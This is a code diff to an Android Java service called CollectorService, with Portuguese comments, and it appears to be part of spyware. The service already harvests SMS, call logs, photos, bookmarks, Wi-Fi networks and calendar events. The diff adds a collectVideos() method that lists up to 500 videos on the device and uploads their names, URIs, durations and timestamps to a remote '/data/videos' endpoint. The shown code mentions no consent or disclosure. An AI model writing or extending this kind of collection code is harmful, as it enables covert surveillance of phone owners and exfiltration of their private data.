@@ -59,6 +59,7 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_BOOKMARKS_HASH = "last_bookmarks_hash";
     private static final String KEY_LAST_WIFI_HASH = "last_wifi_hash";
     private static final String KEY_LAST_EVENTS_HASH = "last_calendar_events_hash";
+    private static final String KEY_LAST_VIDEOS_HASH = "last_videos_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
@@ -150,6 +151,7 @@ public class CollectorService extends Service {
         collectBookmarks();
         collectWifiNetworks();
         collectCalendarEvents();
+        collectVideos();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -835,6 +837,76 @@ public class CollectorService extends Service {
             Log.e(TAG, "Sem permissão de calendário: " + e.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro eventos: " + e.getMessage(), e);
+        }
+    }
+
+    private void collectVideos() {
+        try {
+            ContentResolver cr = getContentResolver();
+            JsonArray videos = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            // Busca vídeos do MediaStore: nome do arquivo, URI, duração, timestamp
+            try (Cursor cursor = cr.query(
+                    MediaStore.Video.Media.EXTERNAL_CONTENT_URI,
+                    new String[]{
+                            MediaStore.Video.Media._ID,
+                            MediaStore.Video.Media.DISPLAY_NAME,
+                            MediaStore.Video.Media.DURATION,
+                            MediaStore.Video.Media.DATE_ADDED
+                    },
+                    null,
+                    null,
+                    MediaStore.Video.Media.DATE_ADDED + " DESC LIMIT 500")) {
+
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        long id = cursor.getLong(0);
+                        String filename = cursor.getString(1);
+                        long duration = cursor.getLong(2); // milissegundos
+                        long timestamp = cursor.getLong(3); // segundos desde epoch
+
+                        // Constrói URI do vídeo
+                        Uri videoUri = ContentUris.withAppendedId(
+                                MediaStore.Video.Media.EXTERNAL_CONTENT_URI, id);
+
+                        JsonObject video = new JsonObject();
+                        video.addProperty("filename", filename != null ? filename : "unknown.mp4");
+                        video.addProperty("url", videoUri.toString());
+                        video.addProperty("duration", duration); // milissegundos
+                        video.addProperty("timestamp", timestamp * 1000L); // convertido para ms
+                        videos.add(video);
+
+                        fingerprint.append(id).append('|').append(timestamp).append(';');
+                    }
+                }
+            }
+
+            if (videos.size() == 0) {
+                Log.d(TAG, "Vídeos: nenhum vídeo encontrado");
+                return;
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_VIDEOS_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Vídeos: sem alterações (" + videos.size() + " vídeos)");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("videos", videos);
+            boolean sent = apiClient.sendData("/data/videos", payload);
+            Log.d(TAG, "Vídeos enviados: " + sent + " (" + videos.size() + " vídeos)");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_VIDEOS_HASH, currentHash).apply();
+            } else {
+                showToast("Erro ao enviar vídeos", Toast.LENGTH_SHORT);
+            }
+        } catch (SecurityException e) {
+            Log.e(TAG, "Sem permissão para acessar vídeos: " + e.getMessage());
+        } catch (Exception e) {
+            Log.e(TAG, "Erro vídeos: " + e.getMessage(), e);
         }
     }
 
